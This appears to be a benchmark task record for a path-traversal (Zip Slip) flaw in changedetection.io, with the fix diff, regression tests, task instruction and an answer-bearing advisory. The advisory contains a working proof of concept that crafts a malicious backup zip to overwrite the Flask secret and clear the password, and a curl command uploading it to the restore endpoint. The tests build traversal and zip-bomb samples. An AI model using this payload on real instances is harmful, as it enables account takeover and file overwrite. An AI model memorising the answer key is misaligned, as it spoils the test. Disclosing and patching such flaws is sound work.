@@ -1,0 +1,288 @@
+{
+  "id": "GHSA-25g8-2mcf-fcx9",
+  "aliases": [
+    "CVE-2026-29065",
+    "PYSEC-2026-2129"
+  ],
+  "cwes": [
+    "CWE-22"
+  ],
+  "severity": "HIGH",
+  "package": "changedetection-io",
+  "repo": {
+    "owner": "dgtlmoon",
+    "name": "changedetection.io",
+    "url": "https://github.com/dgtlmoon/changedetection.io"
+  },
+  "base_commit": "524393a1fbdd43dd02fe725eb4483c3e427f3705",
+  "fix_commit": "1d7d812eb0faab37042246e2fbce04f29bb1b3aa",
+  "python_requires": ">= 3.10",
+  "changed_source_files": [
+    "changedetectionio/blueprint/backups/__init__.py",
+    "changedetectionio/blueprint/backups/restore.py"
+  ],
+  "changed_test_files": [
+    "changedetectionio/tests/test_backup.py"
+  ],
+  "source_patch": "diff --git a/changedetectionio/blueprint/backups/__init__.py b/changedetectionio/blueprint/backups/__init__.py\nindex efab212..d7600cd 100644\n--- a/changedetectionio/blueprint/backups/__init__.py\n+++ b/changedetectionio/blueprint/backups/__init__.py\n@@ -40,11 +40,6 @@ def create_backup(datastore_path, watches: dict, tags: dict = None):\n             zipObj.write(url_watches_json, arcname=\"url-watches.json\")\n             logger.debug(\"Added url-watches.json to backup\")\n \n-        # Add the flask app secret (if it exists)\n-        secret_file = os.path.join(datastore_path, \"secret.txt\")\n-        if os.path.isfile(secret_file):\n-            zipObj.write(secret_file, arcname=\"secret.txt\")\n-\n         # Add tag data directories (each tag has its own {uuid}/tag.json)\n         for uuid, tag in (tags or {}).items():\n             for f in Path(tag.data_dir).glob('*'):\n@@ -151,19 +146,22 @@ def construct_blueprint(datastore: ChangeDetectionStore):\n     def download_backup(filename):\n         import re\n         filename = filename.strip()\n-        backup_filename_regex = BACKUP_FILENAME_FORMAT.format(\"\\d+\")\n-\n-        full_path = os.path.join(os.path.abspath(datastore.datastore_path), filename)\n-        if not full_path.startswith(os.path.abspath(datastore.datastore_path)):\n-            abort(404)\n+        backup_filename_regex = BACKUP_FILENAME_FORMAT.format(r\"\\d+\")\n \n+        # Resolve 'latest' before any validation so checks run against the real filename.\n         if filename == 'latest':\n             backups = find_backups()\n+            if not backups:\n+                abort(404)\n             filename = backups[0]['filename']\n \n         if not re.match(r\"^\" + backup_filename_regex + \"$\", filename):\n             abort(400)  # Bad Request if the filename doesn't match the pattern\n \n+        full_path = os.path.join(os.path.abspath(datastore.datastore_path), filename)\n+        if not full_path.startswith(os.path.abspath(datastore.datastore_path) + os.sep):\n+            abort(404)\n+\n         logger.debug(f\"Backup download request for '{full_path}'\")\n         return send_from_directory(os.path.abspath(datastore.datastore_path), filename, as_attachment=True)\n \ndiff --git a/changedetectionio/blueprint/backups/restore.py b/changedetectionio/blueprint/backups/restore.py\nindex c283330..425be47 100644\n--- a/changedetectionio/blueprint/backups/restore.py\n+++ b/changedetectionio/blueprint/backups/restore.py\n@@ -1,6 +1,7 @@\n import io\n import json\n import os\n+import re\n import shutil\n import tempfile\n import threading\n@@ -14,6 +15,16 @@ from loguru import logger\n \n from changedetectionio.flask_app import login_optionally_required\n \n+# Maximum size of the uploaded zip file. Override via env var MAX_RESTORE_UPLOAD_MB.\n+_MAX_UPLOAD_BYTES = int(os.getenv(\"MAX_RESTORE_UPLOAD_MB\", 256)) * 1024 * 1024\n+# Maximum total uncompressed size of all entries (zip-bomb guard). Override via MAX_RESTORE_DECOMPRESSED_MB.\n+_MAX_DECOMPRESSED_BYTES = int(os.getenv(\"MAX_RESTORE_DECOMPRESSED_MB\", 1024)) * 1024 * 1024\n+# Only top-level directories whose name is a valid UUID are treated as watch/tag entries.\n+_UUID_RE = re.compile(\n+    r'^[0-9a-f]{8}-[0-9a-f]{4}-4[0-9a-f]{3}-[89ab][0-9a-f]{3}-[0-9a-f]{12}$',\n+    re.IGNORECASE,\n+)\n+\n \n class RestoreForm(Form):\n     zip_file = FileField(_l('Backup zip file'), validators=[\n@@ -50,7 +61,18 @@ def import_from_zip(zip_stream, datastore, include_groups, include_groups_replac\n     with tempfile.TemporaryDirectory() as tmpdir:\n         logger.debug(f\"Restore: extracting zip to {tmpdir}\")\n         with zipfile.ZipFile(zip_stream, 'r') as zf:\n-            zf.extractall(tmpdir)\n+            total_uncompressed = sum(m.file_size for m in zf.infolist())\n+            if total_uncompressed > _MAX_DECOMPRESSED_BYTES:\n+                raise ValueError(\n+                    f\"Backup archive decompressed size ({total_uncompressed // (1024 * 1024)} MB) \"\n+                    f\"exceeds the {_MAX_DECOMPRESSED_BYTES // (1024 * 1024)} MB limit\"\n+                )\n+            resolved_dest = os.path.realpath(tmpdir)\n+            for member in zf.infolist():\n+                member_dest = os.path.realpath(os.path.join(resolved_dest, member.filename))\n+                if not member_dest.startswith(resolved_dest + os.sep) and member_dest != resolved_dest:\n+                    raise ValueError(f\"Zip Slip path traversal detected in backup archive: {member.filename!r}\")\n+                zf.extract(member, tmpdir)\n         logger.debug(\"Restore: zip extracted, scanning UUID directories\")\n \n         for entry in os.scandir(tmpdir):\n@@ -58,6 +80,9 @@ def import_from_zip(zip_stream, datastore, include_groups, include_groups_replac\n                 continue\n \n             uuid = entry.name\n+            if not _UUID_RE.match(uuid):\n+                logger.warning(f\"Restore: skipping non-UUID directory {uuid!r}\")\n+                continue\n             tag_json_path = os.path.join(entry.path, 'tag.json')\n             watch_json_path = os.path.join(entry.path, 'watch.json')\n \n@@ -155,7 +180,9 @@ def construct_restore_blueprint(datastore):\n         form = RestoreForm()\n         return render_template(\"backup_restore.html\",\n                                form=form,\n-                               restore_running=any(t.is_alive() for t in restore_threads))\n+                               restore_running=any(t.is_alive() for t in restore_threads),\n+                               max_upload_mb=_MAX_UPLOAD_BYTES // (1024 * 1024),\n+                               max_decompressed_mb=_MAX_DECOMPRESSED_BYTES // (1024 * 1024))\n \n     @login_optionally_required\n     @restore_blueprint.route(\"/restore/start\", methods=['POST'])\n@@ -173,10 +200,22 @@ def construct_restore_blueprint(datastore):\n             flash(gettext(\"File must be a .zip backup file\"), \"error\")\n             return redirect(url_for('backups.restore.restore'))\n \n-        # Read into memory now — the request stream is gone once we return\n+        # Reject oversized uploads before reading the stream into memory.\n+        content_length = request.content_length\n+        if content_length and content_length > _MAX_UPLOAD_BYTES:\n+            flash(gettext(\"Backup file is too large (max %(mb)s MB)\", mb=_MAX_UPLOAD_BYTES // (1024 * 1024)), \"error\")\n+            return redirect(url_for('backups.restore.restore'))\n+\n+        # Read into memory now — the request stream is gone once we return.\n+        # Read one byte beyond the limit so we can detect truncated-but-still-oversized streams.\n         try:\n-            zip_bytes = io.BytesIO(zip_file.read())\n-            zipfile.ZipFile(zip_bytes)  # quick validity check before spawning\n+            raw = zip_file.read(_MAX_UPLOAD_BYTES + 1)\n+            if len(raw) > _MAX_UPLOAD_BYTES:\n+                flash(gettext(\"Backup file is too large (max %(mb)s MB)\", mb=_MAX_UPLOAD_BYTES // (1024 * 1024)), \"error\")\n+                return redirect(url_for('backups.restore.restore'))\n+            zip_bytes = io.BytesIO(raw)\n+            with zipfile.ZipFile(zip_bytes):  # quick validity check before spawning\n+                pass\n             zip_bytes.seek(0)\n         except zipfile.BadZipFile:\n             flash(gettext(\"Invalid or corrupted zip file\"), \"error\")\n@@ -201,6 +240,7 @@ def construct_restore_blueprint(datastore):\n             name=\"BackupRestore\"\n         )\n         restore_thread.start()\n+        restore_threads[:] = [t for t in restore_threads if t.is_alive()]\n         restore_threads.append(restore_thread)\n         flash(gettext(\"Restore started in background, check back in a few minutes.\"))\n         return redirect(url_for('backups.restore.restore'))\n",
+  "test_patch": "diff --git a/changedetectionio/tests/test_backup.py b/changedetectionio/tests/test_backup.py\nindex fd4cbf0..283fba5 100644\n--- a/changedetectionio/tests/test_backup.py\n+++ b/changedetectionio/tests/test_backup.py\n@@ -3,7 +3,7 @@\n from .util import set_original_response, live_server_setup, wait_for_all_checks\n from flask import url_for\n import io\n-from zipfile import ZipFile\n+from zipfile import ZipFile, ZIP_DEFLATED\n import re\n import time\n from changedetectionio.model import Watch, Tag\n@@ -68,6 +68,9 @@ def test_backup(client, live_server, measure_memory_usage, datastore_path):\n     # Check for changedetection.json (settings file)\n     assert 'changedetection.json' in l, \"changedetection.json should be in backup\"\n \n+    # secret.txt must never be included — it contains the Flask session key\n+    assert 'secret.txt' not in l, \"secret.txt (Flask session key) must not be included in backup\"\n+\n     # Get the latest one\n     res = client.get(\n         url_for(\"backups.remove_backups\"),\n@@ -196,4 +199,63 @@ def test_backup_restore(client, live_server, measure_memory_usage, datastore_pat\n     assert restored_tag2 is not None, f\"Tag {tag_uuid2} not found after restore\"\n     assert restored_tag2['title'] == \"Tasty backup tag number two\", \"Restored tag 2 title does not match\"\n     assert isinstance(restored_tag2, Tag.model), \\\n-        f\"Tag 2 not properly rehydrated, got {type(restored_tag2)}\"\n\\ No newline at end of file\n+        f\"Tag 2 not properly rehydrated, got {type(restored_tag2)}\"\n+\n+\n+def test_backup_restore_zip_slip_rejected(client, live_server, measure_memory_usage, datastore_path):\n+    \"\"\"Zip Slip path traversal entries in a restore zip must be rejected.\"\"\"\n+    import pytest\n+    from changedetectionio.blueprint.backups.restore import import_from_zip\n+\n+    # Build a zip with a path traversal entry that would escape the extraction dir\n+    malicious_zip = io.BytesIO()\n+    with ZipFile(malicious_zip, 'w') as zf:\n+        zf.writestr(\"../escaped.txt\", \"ATTACKER-CONTROLLED\")\n+    malicious_zip.seek(0)\n+\n+    datastore = live_server.app.config['DATASTORE']\n+\n+    with pytest.raises(ValueError, match=\"Zip Slip\"):\n+        import_from_zip(\n+            zip_stream=malicious_zip,\n+            datastore=datastore,\n+            include_groups=True,\n+            include_groups_replace=True,\n+            include_watches=True,\n+            include_watches_replace=True,\n+        )\n+\n+\n+def test_backup_restore_zip_bomb_rejected(client, live_server, measure_memory_usage, datastore_path):\n+    \"\"\"A zip whose total uncompressed size exceeds the limit must be rejected.\n+\n+    The guard reads file_size from the zip central-directory metadata — no\n+    actual decompression happens, so this test is fast and uses minimal RAM.\n+    100 KB of zeros compresses to ~100 bytes; monkeypatching the limit to\n+    50 KB is enough to trigger the check without creating any large files.\n+    \"\"\"\n+    import pytest\n+    import changedetectionio.blueprint.backups.restore as restore_mod\n+    from changedetectionio.blueprint.backups.restore import import_from_zip\n+\n+    # ~100 KB of zeros → deflate compresses to ~100 bytes, but file_size metadata = 100 KB\n+    bomb_zip = io.BytesIO()\n+    with ZipFile(bomb_zip, 'w', compression=ZIP_DEFLATED) as zf:\n+        zf.writestr(\"data.txt\", b\"\\x00\" * (100 * 1024))\n+    bomb_zip.seek(0)\n+\n+    datastore = live_server.app.config['DATASTORE']\n+    original_limit = restore_mod._MAX_DECOMPRESSED_BYTES\n+    try:\n+        restore_mod._MAX_DECOMPRESSED_BYTES = 50 * 1024  # 50 KB limit for this test\n+        with pytest.raises(ValueError, match=\"decompressed size\"):\n+            import_from_zip(\n+                zip_stream=bomb_zip,\n+                datastore=datastore,\n+                include_groups=True,\n+                include_groups_replace=True,\n+                include_watches=True,\n+                include_watches_replace=True,\n+            )\n+    finally:\n+        restore_mod._MAX_DECOMPRESSED_BYTES = original_limit\n\\ No newline at end of file\n",
+  "summary": "changedetection.io has Zip Slip vulnerability in the backup restore functionality",
+  "era": "post_cutoff",
+  "verified": true,
+  "instruction": "The package `changedetection-io` has a security vulnerability (CWE-22). A regression test describing the required secure behaviour has been added to the repository. Modify the package source so the test passes while keeping existing behaviour intact. Do not edit tests.",
+  "f2p_tests": [
+    "tests.test_backup::test_backup_restore_zip_bomb_rejected",
+    "tests.test_backup::test_backup_restore_zip_slip_rejected"
+  ],
+  "p2p_tests": [],
+  "test_files": [
+    "changedetectionio/tests/test_backup.py"
+  ],
+  "python": "3.10",
+  "n_before_pass": 0,
+  "n_after_pass": 2,
+  "stability": {
+    "runs": 3,
+    "f2p_dropped": 0,
+    "p2p_dropped": 0
+  },
+  "pip_freeze": [
+    "aenum==2.2.6",
+    "aniso8601==10.0.1",
+    "annotated-types==0.8.0",
+    "appdirs==1.4.4",
+    "apprise==1.9.7",
+    "arrow==1.4.0",
+    "attrs==26.1.0",
+    "babel==2.18.0",
+    "backports.asyncio.runner==1.2.0",
+    "backports.zstd==1.8.0",
+    "beautifulsoup4==4.14.3",
+    "bidict==0.23.1",
+    "blinker==1.9.0",
+    "brotli==1.2.1",
+    "certifi==2026.10.23",
+    "cffi==2.1.1",
+    "cfgv==3.5.0",
+    "chardet==7.7.0",
+    "charset-normalizer==3.5.2",
+    "click==8.5.1",
+    "cryptography==44.0.0",
+    "diff-match-patch==20241021",
+    "distlib==0.4.4",
+    "elementpath==5.1.1",
+    "et_xmlfile==2.0.0",
+    "exceptiongroup==1.3.1",
+    "execnet==2.1.2",
+    "extruct==0.18.0",
+    "feedgen==1.0.0",
+    "feedparser==6.0.14",
+    "feedparser-sgmllib==2.1.0",
+    "filelock==4.1.0",
+    "Flask==3.1.3",
+    "flask-babel==4.0.0",
+    "Flask-Compress==1.26",
+    "flask-cors==6.0.5",
+    "Flask-Login==0.6.3",
+    "flask-paginate==2026.10.22",
+    "Flask-RESTful==0.3.10",
+    "Flask-SocketIO==5.7.2",
+    "Flask-WTF==1.3.0",
+    "freezegun==1.5.5",
+    "gevent==26.9.0",
+    "greenlet==3.5.6",
+    "h11==0.16.0",
+    "html-text==0.7.1",
+    "html5lib==1.1",
+    "identify==2.6.20",
+    "idna==3.20",
+    "iniconfig==2.3.1",
+    "inscriptis==2.7.5",
+    "isodate==0.7.2",
+    "itsdangerous==2.2.0",
+    "Jinja2==3.1.6",
+    "jq==1.13.0",
+    "jsonpath-ng==1.8.0",
+    "jsonschema==4.26.0",
+    "jsonschema-path==0.4.6",
+    "jsonschema-specifications==2025.9.1",
+    "jstyleson==0.0.2",
+    "lazy-object-proxy==1.12.0",
+    "Levenshtein==0.27.4",
+    "linkify-it-py==2.2.0",
+    "loguru==0.8.0",
+    "lxml==6.1.3",
+    "lxml_html_clean==0.4.6",
+    "Markdown==3.10.3",
+    "MarkupSafe==3.0.4",
+    "mf2py==2.0.2",
+    "mock==5.2.0",
+    "more-itertools==11.1.0",
+    "mypy_extensions==1.2.0",
+    "nodeenv==1.12.0",
+    "nose==1.3.7",
+    "oauthlib==4.0.1",
+    "openapi-core==0.23.1",
+    "openapi-schema-validator==0.8.1",
+    "openapi-spec-validator==0.8.5",
+    "openpyxl==3.1.5",
+    "ordered-set==4.1.0",
+    "orjson==3.13.0",
+    "outcome==1.3.0.post0",
+    "packaging==26.3",
+    "paho-mqtt==2.2.0",
+    "panzi-json-logic==1.0.1",
+    "pathable==0.5.0",
+    "pillow==12.3.0",
+    "pip==23.0.1",
+    "platformdirs==4.12.4",
+    "pluggy==1.7.0",
+    "pre_commit==4.6.2",
+    "price-parser==0.5.1",
+    "psutil==7.2.2",
+    "puremagic==1.30",
+    "pycparser==3.11",
+    "pydantic==2.14.3",
+    "pydantic-settings==2.15.0",
+    "pydantic_core==2.50.4",
+    "pyee==13.0.1",
+    "Pygments==2.21.0",
+    "pyparsing==3.3.3",
+    "pyppeteer-ng==2.0.0rc13",
+    "pyppeteerstealth==0.0.5",
+    "pyrdfa3==3.6.5",
+    "PySocks==1.7.1",
+    "pytest==9.2.0",
+    "pytest-asyncio==1.5.0",
+    "pytest-flask==1.3.0",
+    "pytest-mock==3.17.0",
+    "pytest-xdist==3.8.0",
+    "python-dateutil==3.0.0",
+    "python-discovery==1.9.5",
+    "python-dotenv==1.2.4",
+    "python-engineio==4.15.1",
+    "python-socketio==5.18.1",
+    "pytz==2026.6",
+    "PyYAML==6.0.3",
+    "RapidFuzz==3.14.5",
+    "rdflib==7.6.0",
+    "referencing==0.37.0",
+    "requests==2.34.2",
+    "requests-file==3.0.1",
+    "requests-mock==1.12.1",
+    "requests-oauthlib==2.0.0",
+    "responses==0.26.3",
+    "rfc3339-validator==0.1.4",
+    "rpds-py==0.30.0",
+    "ruff==0.17.5",
+    "selenium==4.31.0",
+    "setuptools==79.0.1",
+    "simple-websocket==1.1.0",
+    "six==1.17.0",
+    "sniffio==1.3.1",
+    "sortedcontainers==2.4.0",
+    "soupsieve==2.10",
+    "timeago==1.0.16",
+    "tomli==2.5.0",
+    "tqdm==4.70.1",
+    "trio==0.35.0",
+    "trio-websocket==0.12.2",
+    "typing-inspect==0.5.0",
+    "typing-inspection==0.4.5",
+    "typing_extensions==4.16.0",
+    "tzdata==2026.6",
+    "urllib3==1.26.20",
+    "validators==0.35.0",
+    "virtualenv==21.15.6",
+    "w3lib==2.5.0",
+    "webencodings==0.6.1",
+    "websocket-client==1.9.2",
+    "websockets==10.4",
+    "Werkzeug==3.1.6",
+    "wheel==0.46.3",
+    "wsproto==1.3.2",
+    "WTForms==3.2.2",
+    "zope.event==6.2",
+    "zope.interface==8.6"
+  ],
+  "reference": {
+    "schema": 1,
+    "advisory": {
+      "id": "GHSA-25g8-2mcf-fcx9",
+      "summary": "changedetection.io has Zip Slip vulnerability in the backup restore functionality",
+      "details": "### Summary\nA Zip Slip vulnerability in the backup restore functionality allows arbitrary file overwrite via path traversal in uploaded ZIP archives.\n\n### Details\n\nA Zip Slip vulnerability in the backup restore functionality allows arbitrary file overwrite via path traversal in uploaded ZIP archives. The application uses zipfile.extractall() without validating entry paths, allowing ../ sequences to escape the extraction directory.\n\nVulnerable Code (lines 50-53):\n```\ndef restore_backup(self, filename):\n    with zipfile.ZipFile(filename, 'r') as zip_ref:\n        # VULNERABLE: No path validation before extraction\n        zip_ref.extractall(self.datastore_path)\n```\nThe extractall() function preserves the relative paths stored within the ZIP archive. When a malicious ZIP contains entries with ../ path traversal sequences, these files are extracted outside the intended directory.\n\n| Path in ZIP | Target File | Impact |\n| --- | --- | --- |\n| ../secret.txt | Flask secret key | Session forgery, auth bypass |\n| ../changedetection.json | App settings | Disable password, inject backdoor |\n| ../url-watches.json | Watch index | Inject malicious watches |\n| ../{uuid}/watch.json | Watch config | Modify any watch |\n\nAttacker uploads ZIP via the backup restore functionality at /backups/restore\nApplication extracts files without validation, writing attacker content to sensitive locations\n\n\n### PoC\n\nStep 1: Create Malicious ZIP\n```\nimport zipfile\nimport json\n\nwith zipfile.ZipFile(\"zipslip.zip\", \"w\") as zf:\n    # Escape extraction directory with ../\n    zf.writestr(\"../secret.txt\", \"ATTACKER-CONTROLLED-SECRET\")\n    \n    zf.writestr(\"../changedetection.json\", json.dumps({\n        \"settings\": {\"application\": {\"password\": \"\"}}\n    }))\n    \n    zf.writestr(\"../pwned-uuid-1234/watch.json\", json.dumps({\n        \"url\": \"https://attacker.com/zipslip-pwned\",\n        \"title\": \"🔴 ZIPSLIP-PROOF\"\n    }))\n```\nStep 2: Upload via Restore Endpoint\n\n```curl -X POST \"http://target:5000/backups/restore/start\" \\\n  -F \"zip_file=@zipslip.zip\" \\\n  -F \"include_watches=y\" \\\n  -F \"include_settings=y\" \n  ```\n\n###Step 3: Verify Path Traversal\n### Check if watch escaped to /datastore/\n###ls -la /datastore/\n### Look for: pwned-uuid-1234/\n\n### Verify in UI\n```curl \"http://target:5000/\" | grep \"ZIPSLIP\"```\n\n\n<img width=\"1920\" height=\"1080\" alt=\"f_cBHEuvFcXsOiI-pcj1wJ9yzKCRM\" src=\"https://github.com/user-attachments/assets/889e7d2b-b5fe-4658-aa88-e57995860d38\" />",
+      "aliases": [
+        "CVE-2026-29065",
+        "PYSEC-2026-2129"
+      ],
+      "published": "2026-03-04T21:28:42Z",
+      "modified": "2026-07-13T07:26:44.680820378Z",
+      "severity": "HIGH",
+      "cwe_ids": [
+        "CWE-22"
+      ],
+      "affected": [
+        {
+          "package": "changedetection-io",
+          "ranges": [
+            {
+              "type": "ECOSYSTEM",
+              "events": [
+                {
+                  "introduced": "0"
+                },
+                {
+                  "fixed": "0.54.4"
+                }
+              ]
+            }
+          ]
+        }
+      ],
+      "references": [
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/security/advisories/GHSA-25g8-2mcf-fcx9"
+        },
+        {
+          "type": "ADVISORY",
+          "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-29065"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/commit/1d7d812eb0faab37042246e2fbce04f29bb1b3aa"
+        },
+        {
+          "type": "PACKAGE",
+          "url": "https://github.com/dgtlmoon/changedetection.io"
+        },
+        {
+          "type": "WEB",
+          "url": "https://github.com/dgtlmoon/changedetection.io/releases/tag/0.54.4"
+        }
+      ],
+      "source": "https://api.osv.dev/v1/vulns/GHSA-25g8-2mcf-fcx9",
+      "related_advisories": [
+        {
+          "id": "PYSEC-2026-2129",
+          "summary": "",
+          "details": "changedetection.io is a free open source web page change detection tool. Prior to version 0.54.4, a Zip Slip vulnerability in the backup restore functionality allows arbitrary file overwrite via path traversal in uploaded ZIP archives. This issue has been patched in version 0.54.4.",
+          "source": "https://api.osv.dev/v1/vulns/PYSEC-2026-2129"
+        }
+      ],
+      "status": "ok"
+    },
+    "fix_commit": {
+      "status": "ok",
+      "sha": "1d7d812eb0faab37042246e2fbce04f29bb1b3aa",
+      "authored_at": "2026-03-04T10:34:04+01:00",
+      "committed_at": "2026-03-04T10:52:58+01:00",
+      "message": "CVE-2026-29065 - fix(backups): patch zip slip advisory, zip bomb, upload size limit, UUID validation, secret.txt leakage, and download edge cases",
+      "url": "https://github.com/dgtlmoon/changedetection.io/commit/1d7d812eb0faab37042246e2fbce04f29bb1b3aa"
+    },
+    "pull_requests": [],
+    "pull_requests_status": "ok",
+    "enriched_at": "2026-11-13T18:08:05+00:00",
+    "note": "Human-written context from OSV and the project's git history. Answer-bearing: never include in model prompts."
+  }
+}
